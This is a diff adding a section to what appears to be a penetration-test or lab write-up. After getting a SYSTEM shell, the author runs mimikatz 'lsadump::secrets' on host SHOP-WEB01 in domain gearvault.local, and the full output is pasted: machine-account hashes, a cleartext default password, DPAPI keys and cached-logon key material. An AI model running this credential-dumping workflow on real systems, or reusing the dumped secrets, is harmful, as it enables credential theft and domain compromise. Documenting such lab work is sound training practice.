@@ -530,5 +530,68 @@ I now have a shell as SYSTEM
 
 Then ill just transfer mimikatz over 
 
+https://github.com/gentilkiwi/mimikatz
 
+```python
+PS C:\ProgramData> .\mimikatz.exe "privilege::debug" "lsadump::secrets" "exit"
+.\mimikatz.exe "privilege::debug" "lsadump::secrets" "exit"
+
+  .#####.   mimikatz 2.2.0 (x64) #19041 Sep 19 2022 17:44:08
+ .## ^ ##.  "A La Vie, A L'Amour" - (oe.eo)
+ ## / \ ##  /*** Benjamin DELPY `gentilkiwi` ( benjamin@gentilkiwi.com )
+ ## \ / ##       > https://blog.gentilkiwi.com/mimikatz
+ '## v ##'       Vincent LE TOUX             ( vincent.letoux@gmail.com )
+  '#####'        > https://pingcastle.com / https://mysmartlogon.com ***/
+
+mimikatz(commandline) # privilege::debug
+ERROR kuhl_m_privilege_simple ; RtlAdjustPrivilege (20) c0000061
+
+mimikatz(commandline) # lsadump::secrets
+Domain : SHOP-WEB01
+SysKey : 41bd4fde10b11add34b663cd88c663a2
+
+Local name : SHOP-WEB01 ( S-1-5-21-26834175-2247050468-428124340 )
+Domain name : GEARVAULT ( S-1-5-21-3200346375-2594283208-3089663343 )
+Domain FQDN : gearvault.local
+
+Policy subsystem is : 1.20
+LSA Key(s) : 1, default {d7c26e7d-94f5-307a-3303-c5b37a61a826}
+  [00] {d7c26e7d-94f5-307a-3303-c5b37a61a826} 16c55c1ad24e19885118cf22cfb7ee6c4aa8a1f9a2f8b9a6a0ea16c029ad0383
+
+Secret  : $MACHINE.ACC
+cur/text: knoYns"C=<K> mDA.i:\U$e21Vb))e9,;(ED4`kv:gC7gx@uvkD"6A_'i:-c8\xf)pwJDtR.HX<s3s&&7;Nq.Sn<:MNh8Hn9uUQ/`)[A\fj3&U&86s:qu"-u
+    NTLM:2e91ef67ddb92cc37fef72cd3a514f99
+    SHA1:33aaff911c741a32d9f8cbb3480deb1fca936c15
+old/text: knoYns"C=<K> mDA.i:\U$e21Vb))e9,;(ED4`kv:gC7gx@uvkD"6A_'i:-c8\xf)pwJDtR.HX<s3s&&7;Nq.Sn<:MNh8Hn9uUQ/`)[A\fj3&U&86s:qu"-u
+    NTLM:2e91ef67ddb92cc37fef72cd3a514f99
+    SHA1:33aaff911c741a32d9f8cbb3480deb1fca936c15
+
+Secret  : DefaultPassword
+cur/text: BrowN!!!2026
+
+Secret  : DPAPI_SYSTEM
+cur/hex : 01 00 00 00 8f d7 98 da db ec e5 14 c1 68 ee 84 8f a7 03 3d 7b 62 4b cd 00 ac 7d 20 02 23 78 64 b9 3d 7c c2 4c 96 97 2f 8d 33 e5 3e 
+    full: 8fd798dadbece514c168ee848fa7033d7b624bcd00ac7d2002237864b93d7cc24c96972f8d33e53e
+    m/u : 8fd798dadbece514c168ee848fa7033d7b624bcd / 00ac7d2002237864b93d7cc24c96972f8d33e53e
+old/hex : 01 00 00 00 b3 86 c5 50 bf 30 03 f5 86 e8 1a 45 53 a6 2e 9f 11 62 7b ba fb f4 d5 87 22 2a 13 1a 5b f0 5b 26 a3 b4 f6 79 76 42 97 c4 
+    full: b386c550bf3003f586e81a4553a62e9f11627bbafbf4d587222a131a5bf05b26a3b4f679764297c4
+    m/u : b386c550bf3003f586e81a4553a62e9f11627bba / fbf4d587222a131a5bf05b26a3b4f679764297c4
+
+Secret  : M$MachineBoundCertificate
+cur/hex : 76 00 00 00 01 00 00 00 03 03 00 00 03 03 00 00 00 00 00 00 17 00 00 00 64 00 00 00 01 00 00 00 01 01 00 00 01 00 00 00 4f 03 5e f2 2b e3 d1 4b 91 30 c4 79 46 6e 78 19 10 af 65 98 ea cd 01 07 83 15 ee 23 94 3a d4 b8 91 7d e4 7b ff c2 bf dc 05 a7 88 99 b3 a0 3d 82 01 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 01 00 00 00 88 02 00 00 4c 73 61 49 73 6f 41 73 79 6d 6d 65 74 72 69 63 4b 65 79 42 6c 6f 62 b9 0e 0c cc 8d 92 b0 f2 d5 25 6d 85 0c e2 3e 74 61 64 7c 27 23 03 58 27 ae ef bc 72 eb 33 b4 13 bb 5b 80 63 bc da b6 c9 82 c1 b4 74 8b ff 4f 1b bd d0 1a 96 df ab 7e a4 fd 3c 62 13 7c ef f1 a7 22 d4 13 38 8c f5 80 de 8d ca 89 cd f6 9e a7 c2 a6 9b 78 c3 55 e5 92 86 5f e6 2c 49 c5 5f f5 48 a2 56 88 6e ca 85 3a f6 f7 6c 4a 54 a9 77 84 b4 f8 a1 1e cf a9 da c7 62 9d 28 7e 70 0e 04 11 25 1e 67 eb 6b 47 eb 12 8e 53 62 68 e5 fc 19 a8 22 8d 69 d7 37 b8 2b ff ac 18 b5 74 2e 14 5f 22 ae e2 c0 da f4 c4 ed 6f 28 a7 e5 af 83 35 ae 37 96 71 7a a8 c4 ab 19 94 fa ee 04 3d 06 b8 67 70 57 06 d0 70 10 07 44 ce 62 6e e1 3d 1d ff de c9 f3 36 31 c0 b4 59 6c 7e 58 99 fa 65 25 22 cd 99 d3 dc c0 de 9f cd b1 d9 9c 2d d1 2e f2 91 cf cb 99 c8 0e 56 33 ec e3 be ea 82 7a 2f df 54 dc 7a a6 e1 b5 5c 88 c8 6c 26 d1 69 80 30 aa d6 43 bd c5 18 65 78 ad bc 09 86 b6 59 68 a6 3b 1f 04 82 9f 1b 27 8a bd 68 ba d4 51 08 52 73 6f 33 d2 39 0f be 63 22 7e 27 1d 78 0b 32 b5 16 32 2e 53 b9 33 b6 4b cc ba a7 58 41 d9 ad 56 6e 3f fe 6a 6c e0 36 81 76 a9 63 8e 55 72 50 fa 2f 73 04 12 eb 86 02 85 eb 42 18 ff a9 ea ce 25 ff 01 4d b5 e3 1d c9 3b 63 86 a0 19 0f 47 c1 e9 8a b8 4b dd 50 38 fd 09 44 75 0f 7a 50 fa b0 b0 27 b2 2f f0 47 89 f4 b5 26 e6 03 7b b6 e7 2a 1d 9c d8 8a d0 27 47 0a 67 09 c8 f6 81 19 ec 40 ac c3 78 72 21 50 32 aa 68 29 51 1e e8 59 ba a9 65 a4 41 98 57 ea fc 0e 87 0e 26 7c 40 f0 e8 ee 57 2d 08 04 8a 33 13 8c ab 32 d3 e9 46 74 28 3e 6b 34 20 69 df 13 14 85 81 f5 d0 bb 8b b1 b8 4f 26 4c a1 49 c7 03 4c ee a7 a6 75 06 87 81 21 68 98 60 90 64 b6 48 5a ba 0d 71 52 cd 0e 1d 2d c9 22 76 bb 2a df 0c 62 35 57 59 ba a9 a1 63 44 dc 22 99 28 76 19 f1 22 0a ab 33 07 9b 6b 2e c8 61 53 29 f1 31 d5 cf 0d 82 57 9c 00 24 e5 89 d3 d7 52 89 42 cb ed d1 e2 99 00 dd ea 8a 13 b0 80 d7 b1 ff 9d e0 87 74 b5 31 56 d3 ef 90 28 57 a6 67 d8 a0 51 54 21 3c c9 72 f0 38 d1 3b 95 4e ef bb 7e cd f6 95 35 df b4 b3 41 03 17 e1 ef 3d 3e d8 da 8d 08 4c b0 15 5b 30 5c 9d 79 d9 f8 fb 4a 20 00 00 00 01 00 00 00 af 02 00 00 30 82 02 ab 30 82 01 93 a0 03 02 01 02 02 01 01 30 0d 06 09 2a 86 48 86 f7 0d 01 01 0b 05 00 30 18 31 16 30 14 06 03 55 04 03 0c 0d 43 4e 3d 53 48 4f 50 2d 57 45 42 30 31 30 20 17 0d 32 36 31 30 30 38 31 33 35 36 33 38 5a 18 0f 32 31 32 36 30 39 31 34 31 33 35 36 33 38 5a 30 18 31 16 30 14 06 03 55 04 03 0c 0d 43 4e 3d 53 48 4f 50 2d 57 45 42 30 31 30 82 01 22 30 0d 06 09 2a 86 48 86 f7 0d 01 01 01 05 00 03 82 01 0f 00 30 82 01 0a 02 82 01 01 00 d8 0e 13 e6 4b 4e d4 7b 91 ea 0d 56 29 fd 07 ba 77 4b 60 50 ce 85 d9 21 37 7e 17 4c d0 89 a8 12 4b a4 0f c3 f8 03 aa 4a 71 f7 84 1a a6 49 53 34 73 13 07 35 54 0e 09 7a 9a bf 3a d2 3a 17 88 4f 35 76 d4 9d 34 63 23 1a c0 17 85 4a 53 0a 90 31 16 7d 40 db 15 5e 12 a2 04 18 3d d0 69 29 c9 80 f8 7e bc ef 1f b1 80 d3 b2 35 0f 28 20 a0 ba 16 a3 bb d6 b4 99 a6 63 cb a8 f9 92 0b 40 10 50 c8 1f 83 ae b8 c3 2a 14 aa f2 7a 74 c0 34 25 3d d8 ce 68 d5 8f bd ba ff b2 c0 78 f8 1f bb 35 40 93 a4 d1 2f ef e4 af 3f 7d 4d bc 28 d4 4c d2 46 c3 f2 c3 6d 8f 82 4b be 4f b6 ca 88 6b fd 0e 0f 12 5b 1e cb 1b b6 41 9c 54 2b c3 d3 d6 a2 cd d9 d8 d4 e7 c1 5f 84 37 30 f9 05 f9 21 30 21 ab 95 50 07 32 50 e0 92 85 81 73 76 fd f9 c7 1c 4d 16 85 be 28 f3 c7 21 f6 95 5f 59 55 79 8a 75 9a ea e9 02 03 01 00 01 30 0d 06 09 2a 86 48 86 f7 0d 01 01 0b 05 00 03 82 01 01 00 d6 0b 89 9f 49 0e ad ab d4 54 f1 12 83 50 28 f1 91 a3 45 f0 cf 65 5b 98 f8 5a 3b 26 33 7c df 19 43 e8 0a ec 7f 29 90 4f 6d 63 54 61 7b a1 c2 8f cd 22 f3 76 1e 66 44 1e de 65 96 70 b0 50 cb 26 ff 90 61 02 20 32 b0 42 40 e6 2f 67 1f 0b 34 f6 01 9b ca 6b 01 7a 0c 88 39 fc 6f c2 10 66 b0 ba c4 28 02 5a 1c 61 06 01 4a bc ab c1 91 52 8a f9 ac 3f 35 67 91 33 c7 d7 b2 6f 3b fe f7 26 39 38 97 db f3 8b 89 e6 63 9e 48 f2 ae a5 e1 a7 6b ab 78 b8 c8 42 98 e5 f8 8d 1f 34 7c 33 2e 33 f1 0c 30 11 6e 62 81 53 96 a4 0e fa a6 84 1e 78 07 e5 d0 d6 7e da 0e 4b 38 45 59 82 c1 8c 2f 4d fd d1 f1 29 b5 cc 88 51 bc c6 91 f7 20 44 cf 3f 1d 2a 08 11 b5 9c 56 79 a6 5a b4 40 14 c5 2d 71 1d 3c 06 6c 48 1b 4f c6 a0 49 2d 9c e3 f0 fb 66 e8 9a 4c 14 b4 b7 61 6a 33 a4 a8 86 17 e8 82 9d 13 f8 
+
+Secret  : NL$KM
+cur/hex : d6 f9 1e be 20 95 21 6a 88 22 1f 5c 92 ce 2c 8a bb cf 2c 38 59 53 a4 3a ef a0 03 da ea a5 a8 cf 0e 6f 91 92 02 3e 5b 45 40 e2 c7 a8 d5 da 8b 11 6d 77 6b 5f 3f 78 48 12 0f bf a8 ce 06 c2 c6 7c 
+old/hex : d6 f9 1e be 20 95 21 6a 88 22 1f 5c 92 ce 2c 8a bb cf 2c 38 59 53 a4 3a ef a0 03 da ea a5 a8 cf 0e 6f 91 92 02 3e 5b 45 40 e2 c7 a8 d5 da 8b 11 6d 77 6b 5f 3f 78 48 12 0f bf a8 ce 06 c2 c6 7c 
+
+mimikatz(commandline) # exit
+Bye!
+PS C:\ProgramData> 
+```
+
+Ill then dump LSA
+
+```python
+
+```
 
